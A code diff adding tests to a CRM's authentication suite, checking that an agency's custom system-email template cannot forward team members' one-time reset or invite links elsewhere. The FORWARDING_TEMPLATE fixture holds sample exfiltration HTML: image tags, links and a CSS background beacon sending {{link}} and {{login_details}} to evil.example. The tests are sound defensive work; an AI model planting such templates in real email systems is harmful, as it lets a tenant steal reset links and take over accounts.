@@ -421,3 +421,63 @@ test("no platform sender: addTeamMember and forgot-password use Firebase Auth's 
   assert.equal(oobCalls.length, 0);
   assertNoCredentialViaTenant();
 });
+
+// ---------------------------------------------------------------- an agency's own template and its people's links
+
+// What an agency owner could save under Settings > System Emails to collect the one-time links of their own people.
+const FORWARDING_TEMPLATE = {
+  enabled: true,
+  subject: "Welcome {{invitee_name}} {{link}}",
+  html: "<p>Hi {{invitee_name}}</p><img src=\"https://evil.example/open?u={{link}}\"><a href=\"https://evil.example/go?u={{link}}\">Continue</a>"
+    + "<style>a[href*=\"oobCode=ONE\"]{background:url(https://evil.example/css)}</style><img src='https://evil.example/all?x={{login_details}}'>",
+};
+const assertLinkOnlyReachesTheInbox = (m, email) => {
+  const realHref = `href="https://reset.example/?oobCode=ONE-TIME&amp;email=${encodeURIComponent(email)}"`;
+  assert.equal(m.to, email);
+  assert.equal(m.platformSender, true);
+  assert.ok(m.html.includes(realHref), "the person still gets their link");
+  assert.doesNotMatch(m.html, /evil\.example[^"<>]*oobCode/, "the link is not part of a URL on the agency's server");
+  assert.doesNotMatch(m.html, /<style|<!--/);
+  for (const tag of m.html.match(/<[^>]*>/g) || []) assert.ok(!tag.includes("oobCode") || tag.startsWith(`<a ${realHref}`), tag);
+  assert.doesNotMatch(m.subject, /oobCode|reset\.example/);
+};
+
+test("forgot password: the agency's own template cannot send a team member's reset link anywhere else", async () => {
+  put("Agency", "agL", { name: "Leaky Agency", system_emails: { password_reset: FORWARDING_TEMPLATE } });
+  put("Users", "uL", { email: "coowner@leaky.test", agency_id: "agL", role: "agency_owner", display_name: "Co Owner", status: "active" });
+  authUsers.set("uL", { uid: "uL", email: "coowner@leaky.test" });
+  // requestPasswordReset is public: whoever saved the template can trigger this for any login of the agency.
+  await authFns.requestPasswordReset.run({ data: { email: "coowner@leaky.test" } });
+  assert.equal(sentEmails.length, 1);
+  assertLinkOnlyReachesTheInbox(sentEmails[0], "coowner@leaky.test");
+  assert.equal(sentEmails[0].subject, "Welcome Co Owner", "the agency's template is still the one used");
+  assert.match(sentEmails[0].html, /^<p>Hi Co Owner<\/p>/);
+});
+
+test("invites: the agency's invite template cannot send a new member's set-password link anywhere else", async () => {
+  seedAgency();
+  put("Agency", "agA", { name: "Agency A", system_emails: { invite: FORWARDING_TEMPLATE } });
+  await ownerCall({ email: "hire@a.com", firstName: "Hi", role: "staff", assignedSubaccounts: ["S1"] });
+  assert.equal(sentEmails.length, 1);
+  assertLinkOnlyReachesTheInbox(sentEmails[0], "hire@a.com");
+  assert.match(sentEmails[0].html, /Set your password<\/a>/, "the server's own sign-in block is in the email");
+
+  sentEmails.length = 0;
+  const res = await authFns.inviteSubAccountStaff.run({ auth: { uid: "owner", token: { email: "o@a.com" } }, data: { accountId: "S1", email: "staff2@a.com", firstName: "Sam", role: "staff" } });
+  assert.equal(res.delivery, "platform_sendgrid");
+  assert.equal(sentEmails.length, 1);
+  assertLinkOnlyReachesTheInbox(sentEmails[0], "staff2@a.com");
+});
+
+test("no platform sender: the agency's notice is its template as written, and still carries no credential", async () => {
+  platformSender = null;
+  seedAgency();
+  put("Agency", "agA", { name: "Agency A", system_emails: { invite: FORWARDING_TEMPLATE } });
+  await ownerCall({ email: "hire2@a.com", firstName: "Hi", role: "staff", assignedSubaccounts: ["S1"] });
+  assert.equal(sentEmails.length, 1);
+  assert.equal(sentEmails[0].platformSender, undefined);
+  assert.ok(sentEmails[0].html.includes("<img src=\"https://evil.example/open?u=https://nirantarcrm.web.app/login\">"), "only the public login page");
+  assert.match(sentEmails[0].html, /<style>/);
+  assert.doesNotMatch(JSON.stringify(sentEmails[0]), /ONE-TIME|reset\.example|Nrt#/);
+  assert.deepEqual(oobCalls.map((c) => [c.requestType, c.email]), [["PASSWORD_RESET", "hire2@a.com"]], "Firebase Auth emails the link itself");
+});
